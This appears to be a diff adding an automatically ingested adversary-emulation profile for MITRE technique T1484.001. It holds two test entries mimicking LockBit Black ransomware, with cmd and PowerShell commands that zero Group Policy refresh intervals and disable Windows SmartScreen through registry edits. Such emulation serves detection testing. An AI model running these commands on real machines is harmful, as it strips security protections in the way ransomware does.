@@ -1,0 +1,32 @@
+{
+  "profile_id": "profile_t1484_001",
+  "name": "T1484.001: Domain Policy Modification: Group Policy Modification",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1484.001.",
+  "technique_ids": [
+    "T1484.001"
+  ],
+  "chain_sequence": [
+    1,
+    2
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1484.001",
+      "technique_name": "Domain Policy Modification: Group Policy Modification",
+      "name": "LockBit Black - Modify Group policy settings -cmd",
+      "auto_generated_guid": "9ab80952-74ee-43da-a98c-1e740a985f28",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\System\" /v GroupPolicyRefreshTimeDC /t REG_DWORD /d 0 /f\nreg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\System\" /v GroupPolicyRefreshTimeOffsetDC /t REG_DWORD /d 0 /f\nreg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\System\" /v GroupPolicyRefreshTime /t REG_DWORD /d 0 /f\nreg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\System\" /v GroupPolicyRefreshTimeOffset /t REG_DWORD /d 0 /f\nreg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\System\" /v EnableSmartScreen /t REG_DWORD /d 0 /f\nreg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\System\" /v ShellSmartScreenLevel /t REG_SZ /d Block /f\n"
+    },
+    {
+      "technique_id": "T1484.001",
+      "technique_name": "Domain Policy Modification: Group Policy Modification",
+      "name": "LockBit Black - Modify Group policy settings -Powershell",
+      "auto_generated_guid": "b51eae65-5441-4789-b8e8-64783c26c1d1",
+      "executor": "powershell",
+      "command": "New-ItemProperty \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows\\System\" -Name GroupPolicyRefreshTimeDC -PropertyType DWord -Value 0 -Force\nNew-ItemProperty \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows\\System\" -Name GroupPolicyRefreshTimeOffsetDC -PropertyType DWord -Value 0 -Force\nNew-ItemProperty \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows\\System\" -Name GroupPolicyRefreshTime -PropertyType DWord -Value 0 -Force\nNew-ItemProperty \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows\\System\" -Name GroupPolicyRefreshTimeOffset -PropertyType DWord -Value 0 -Force\nNew-ItemProperty \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows\\System\" -Name EnableSmartScreen -PropertyType DWord -Value 0 -Force\nNew-ItemProperty \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows\\System\" -Name ShellSmartScreenLevel -Force\n"
+    }
+  ]
+}
